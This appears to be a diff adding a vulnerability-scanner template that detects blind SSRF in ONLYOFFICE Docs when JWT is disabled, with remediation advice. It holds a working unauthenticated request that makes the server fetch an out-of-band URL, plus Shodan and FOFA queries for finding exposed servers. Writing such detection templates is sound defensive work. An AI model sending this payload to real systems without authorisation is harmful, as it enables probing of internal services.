@@ -1,0 +1,76 @@
+id: onlyoffice-docs-converter-ssrf
+
+info:
+  name: ONLYOFFICE Docs Conversion API without JWT - Blind SSRF
+  author: pdneo
+  severity: high
+  description: |
+    ONLYOFFICE Docs (Document Server) runs with JWT disabled, so its document conversion API accepts unsigned requests and downloads any source URL given in the request. The template first checks that an empty request to /converter (ONLYOFFICE Docs 5.5 and later) is rejected as a parameter error (-7) rather than a token error (-8), then asks /ConvertService.ashx to fetch an out-of-band URL as a plain text document.
+  impact: |
+    Unauthenticated attackers can make the Document Server download arbitrary URLs, use its converters on attacker-supplied files and, where private addresses are allowed, reach internal services.
+  remediation: |
+    Enable JWT (JWT_ENABLED=true with a strong JWT_SECRET, or services.CoAuthoring.token.enable.request.inbox/outbox in local.json) and configure the same secret in the integrating application. On 10.0 or later, set services.CoAuthoring.server.convertServiceEnable to false if the conversion API is not used, and keep allowPrivateIPAddress disabled.
+  reference:
+    - https://api.onlyoffice.com/docs/docs-api/additional-api/conversion-api/request/
+    - https://api.onlyoffice.com/docs/docs-api/additional-api/conversion-api/error-codes/
+    - https://api.onlyoffice.com/docs/docs-api/get-started/how-it-works/security/
+    - https://github.com/ONLYOFFICE/server/blob/master/DocService/sources/converterservice.js
+    - https://www.rapid7.com/blog/post/ve-from-view-only-access-to-container-root-five-vulnerabilities-in-onlyoffice-docs-fixed/
+  classification:
+    cpe: cpe:2.3:a:onlyoffice:document_server:*:*:*:*:*:*:*:*
+  metadata:
+    max-request: 2
+    vendor: onlyoffice
+    product: document_server
+    shodan-query: http.html:"ONLYOFFICE Docs"
+    fofa-query: body="/web-apps/apps/api/documents/api.js"
+  tags: onlyoffice,document-server,ssrf,oast,misconfig,unauth,intrusive,vuln
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        POST /converter HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        Accept: application/json
+
+        {}
+
+    matchers-condition: and
+    matchers:
+      - type: regex
+        part: body
+        internal: true
+        regex:
+          - '^\{"error":-7\}$'
+
+      - type: word
+        part: header
+        internal: true
+        words:
+          - "application/json"
+
+  - raw:
+      - |
+        POST /ConvertService.ashx HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/json
+        Accept: application/json
+
+        {"async":false,"filetype":"txt","outputtype":"txt","key":"{{randstr}}","url":"http://{{interactsh-url}}/a.txt"}
+
+    matchers-condition: and
+    matchers:
+      - type: word
+        part: interactsh_protocol
+        words:
+          - "http"
+
+      - type: regex
+        part: body
+        regex:
+          - '^\{"fileUrl":"[^"]*","fileType":"[^"]*","percent":[0-9]+,"endConvert":(?:true|false)\}$'
+          - '^\{"error":-[0-9]+\}$'
+        condition: or
